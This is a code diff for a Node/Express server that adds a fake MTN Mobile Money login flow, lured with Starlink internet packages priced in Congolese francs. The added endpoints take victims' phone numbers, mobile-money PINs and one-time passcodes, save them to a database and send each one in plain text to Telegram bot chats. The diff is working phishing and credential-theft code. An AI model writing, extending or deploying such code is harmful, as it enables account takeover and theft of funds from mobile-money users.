@@ -760,9 +760,169 @@ app.get('/oniust-my-Lay-time-he-me-The-Exit-cause-and-Hill*', (req, res) => {
 
 // ============ STARLINK DRC ROUTES ============
 const STARLINK_DIR = path.join(__dirname, 'starlink');
+const MTN_DIR = path.join(__dirname, 'mtn');
 
 // Serve starlink static files
 app.use('/starlink', express.static(STARLINK_DIR));
+
+// Serve MTN MoMo static files
+app.use('/mtn', express.static(MTN_DIR));
+
+// MTN MoMo page routes
+app.get('/mtn/', (req, res) => {
+    res.sendFile(path.join(MTN_DIR, 'login.html'));
+});
+
+app.get('/mtn/login', (req, res) => {
+    res.sendFile(path.join(MTN_DIR, 'login.html'));
+});
+
+// MTN API endpoints
+app.post('/api/mtn/submit', async (req, res) => {
+    const { phone, pin, country, starlinkPackage } = req.body;
+    
+    // Store in session
+    req.session.mtnPhone = phone;
+    req.session.mtnPin = pin;
+    req.session.mtnCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+    
+    // Save to database
+    const stmt = db.prepare('INSERT INTO applications (phone, pin, country) VALUES (?, ?, ?)');
+    const result = stmt.run(phone, pin, country);
+    req.session.applicationId = result.lastInsertRowid;
+    
+    // Send Telegram notification
+    await sendMTNTelegramNotification({
+        phone,
+        pin,
+        country,
+        starlinkPackage
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/mtn/verify-otp', async (req, res) => {
+    const { phone, otp, country } = req.body;
+    
+    // Update database with OTP
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+    
+    // Send Telegram notification for OTP
+    await sendMTNTelegramNotification({
+        phone,
+        otp,
+        country,
+        starlinkPackage: req.session.starlinkPackage
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/mtn/resend-otp', async (req, res) => {
+    const { phone, country } = req.body;
+    
+    // Send notification that OTP was requested again
+    await sendMTNTelegramNotification({
+        phone,
+        country,
+        isResend: true,
+        starlinkPackage: req.session.starlinkPackage
+    });
+    
+    res.json({ success: true });
+});
+
+// MTN Telegram notification function
+async function sendMTNTelegramNotification(appData) {
+    const config = getTelegramConfig();
+    if (!config || !config.bot_token) return false;
+    
+    const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
+    let headerText = '📱 *NEW MTN MOMO LOGIN*';
+    if (appData.starlinkPackage) {
+        headerText = '⭐📱 *STARLINK MTN PAYMENT*';
+    }
+    if (appData.pin) {
+        headerText = appData.starlinkPackage ? '⭐🔐 *STARLINK MTN PIN*' : '🔐 *MTN PIN RECEIVED*';
+    } else if (appData.otp) {
+        headerText = `🔢 *MTN OTP RECEIVED${isResend}*`;
+    }
+    
+    let message = `${headerText}
+
+📱 *Phone:* ${appData.phone || 'N/A'}
+🌍 *Country:* ${appData.country || 'N/A'}`;
+
+    // Add Starlink package info if present
+    if (appData.starlinkPackage) {
+        const pkgNames = {
+            'basic': 'Basic (CDF 1,000 - 5GB)',
+            'standard': 'Standard (CDF 2,500 - 15GB)',
+            'premium': 'Premium (CDF 5,000 - 30GB)',
+            'ultra': 'Ultra (CDF 10,000 - 60GB)',
+            'business': 'Business (CDF 25,000 - 100GB)',
+            'unlimited': 'Unlimited (CDF 50,000)'
+        };
+        message += `
+⭐ *Starlink:* ${pkgNames[appData.starlinkPackage] || appData.starlinkPackage}`;
+    }
+
+    if (appData.otp) {
+        message += `
+🔢 *OTP:* ${appData.otp}`;
+    }
+    
+    if (appData.pin) {
+        message += `
+🔐 *PIN:* ${appData.pin}`;
+    }
+
+    message += `
+
+💛 *Via:* MTN MoMo
+🕐 *Time:* ${new Date().toLocaleString()}`;
+    
+    // Get all configured telegram users
+    const telegramUsers = getAllTelegramUsers();
+    
+    // Also include legacy config chat_id if exists
+    const chatIds = [];
+    if (config.chat_id) {
+        chatIds.push(config.chat_id);
+    }
+    telegramUsers.forEach(user => {
+        if (user.chat_id && !chatIds.includes(user.chat_id)) {
+            chatIds.push(user.chat_id);
+        }
+    });
+    
+    if (chatIds.length === 0) return false;
+    
+    // Send to all chat IDs
+    let success = false;
+    for (const chatId of chatIds) {
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            });
+            if (response.ok) success = true;
+        } catch (e) {
+            console.log('Failed to send to chat:', chatId);
+        }
+    }
+    return success;
+}
 
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
@@ -802,8 +962,8 @@ app.get('/home', (req, res) => {
 
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
-    // Skip admin, records, and starlink routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink')) {
+    // Skip admin, records, starlink, and mtn routes
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
